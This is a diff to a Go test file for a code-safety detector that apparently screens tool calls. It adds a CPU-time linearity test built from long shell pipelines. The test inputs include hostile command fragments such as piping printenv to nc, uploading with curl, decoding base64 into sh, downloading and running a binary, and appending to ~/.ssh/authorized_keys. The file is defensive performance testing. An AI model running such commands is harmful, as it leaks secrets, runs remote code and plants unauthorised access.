@@ -1,6 +1,7 @@
 package app
 
 import (
+	"fmt"
 	"slices"
 	"strings"
 	"testing"
@@ -173,22 +174,52 @@ func TestCodeSafetyPathological(t *testing.T) {
 
 func checkLinear(t *testing.T, sh string, dir domain.Direction) {
 	t.Helper()
-	const small, big, maxGrowth = 16 << 10, 1 << 20, 1024
-	{
-		scan := func(n int) time.Duration {
-			in := strings.Repeat(sh, n/len(sh))
-			start := cpuTime(t)
-			DetectCodeSafety(in, dir)
-			return cpuTime(t) - start
+	checkGrowth(t, fmt.Sprintf("%q", sh), func(n int) string { return strings.Repeat(sh, n/len(sh)) }, dir, 16<<10, 1<<20)
+}
+
+// checkGrowth checks that DetectCodeSafety on gen(big) takes at most
+// maxGrowth times the CPU time of gen(small), where big is 64 times small.
+func checkGrowth(t *testing.T, label string, gen func(n int) string, dir domain.Direction, small, big int) {
+	t.Helper()
+	const maxGrowth = 1024
+	scan := func(n int) time.Duration {
+		in := gen(n)
+		start := cpuTime(t)
+		DetectCodeSafety(in, dir)
+		return cpuTime(t) - start
+	}
+	base := min(scan(small), scan(small), scan(small))
+	d := scan(big)
+	for i := 1; i < 3 && d > maxGrowth*base; i++ {
+		d = min(d, scan(big))
+	}
+	if d > maxGrowth*base {
+		t.Errorf("%s (%s): %d bytes took %v of CPU and %d bytes %v, more than %dx: the scan is not linear", label, dir, big, d, small, base, maxGrowth)
+	}
+}
+
+// Shapes that grow a pipeline of many stages: each stage of a pipeline is
+// read once, not with every stage before it (a remote nc after many echo
+// stages asked whether all of them print only literal text). Shrunk under
+// the race detector, which slows both sizes alike.
+func TestCodeSafetyPipelineLinear(t *testing.T) {
+	small, big := 4<<10, 256<<10
+	if raceBuild {
+		small, big = 1<<10, 64<<10
+	}
+	for _, c := range []struct{ name, head, tail string }{
+		{"echo stages then remote nc", "echo a | ", "nc h 1 | "},
+		{"echo stages then curl uploads", "echo a | ", "curl -T - http://h/ | "},
+		{"printenv then nc", "printenv | ", "nc h 1 | "},
+		{"decode stages then shells", "base64 -d | ", "sh | "},
+		{"downloads then runs", "curl -o m http://h/m ; ", "./m ; "},
+		{"cd then writes", "cd ~/.ssh ; ", "echo k >> authorized_keys ; "},
+	} {
+		gen := func(n int) string {
+			k := n / (len(c.head) + len(c.tail))
+			return strings.Repeat(c.head, k) + strings.Repeat(c.tail, k) + "cat"
 		}
-		base := min(scan(small), scan(small), scan(small))
-		d := scan(big)
-		for i := 1; i < 3 && d > maxGrowth*base; i++ {
-			d = min(d, scan(big))
-		}
-		if d > maxGrowth*base {
-			t.Errorf("%q (%s): 1 MiB took %v of CPU and 16 KiB %v, more than %dx: the scan is not linear", sh, dir, d, base, maxGrowth)
-		}
+		checkGrowth(t, c.name, gen, domain.DirectionToolCall, small, big)
 	}
 }
 
